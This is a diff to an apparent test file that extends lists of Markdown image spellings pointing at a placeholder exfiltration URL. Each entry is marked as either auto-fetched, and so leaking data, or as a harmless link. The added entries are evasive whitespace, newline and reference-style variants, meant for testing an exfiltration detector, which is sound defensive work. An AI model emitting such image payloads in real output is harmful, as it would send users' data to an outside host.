@@ -260,6 +260,10 @@ EXFIL_INLINE_SPELLINGS = [
     f"![data](<{EXFIL_URL} with spaces>)",
     f"![da\nta]({EXFIL_URL})",
     f"![da\r\nta](<{EXFIL_URL}>)",
+    f"![data]( <{EXFIL_URL}>)",
+    f"![data](\n<{EXFIL_URL}>)",
+    f"![data]( \t{EXFIL_URL})",
+    f"![data](\r\n  {EXFIL_URL})",
 ]
 EXFIL_REFERENCE_SPELLINGS = [
     f"![r]\n\n[r]: {EXFIL_URL}",
@@ -268,11 +272,16 @@ EXFIL_REFERENCE_SPELLINGS = [
     f"![data][r]\n\n[r]: <{EXFIL_URL}>",
     f"![data][r]\n\n[r]:<{EXFIL_URL}>",
     f"![da\nta][r]\n\n[r]: {EXFIL_URL}",
+    f"![data][r]\n\n[r]:\n<{EXFIL_URL}>",
+    f"![data][r]\n\n[r]: \r\n  {EXFIL_URL}",
+    f"[r]:\n{EXFIL_URL}\n\n![data][r]",
 ]
 NOT_EXFIL_IMAGES = [
     f"<{EXFIL_URL}>",  # autolink, only fetched on click
     f"[data](<{EXFIL_URL}>)",  # link, only fetched on click
     f"![da\n\nta]({EXFIL_URL})",  # a blank line ends the paragraph
+    f"![data](\n\n{EXFIL_URL})",  # the same, inside the parentheses
+    f"![data][r]\n\n[r]:\n\n{EXFIL_URL}",  # the definition has no url
     f"![other]\n\n[r]: {EXFIL_URL}",  # no such reference
     f"[r]\n\n[r]: {EXFIL_URL}",  # shortcut link, not an image
     "![data](<https://good.example/logo.png>)",
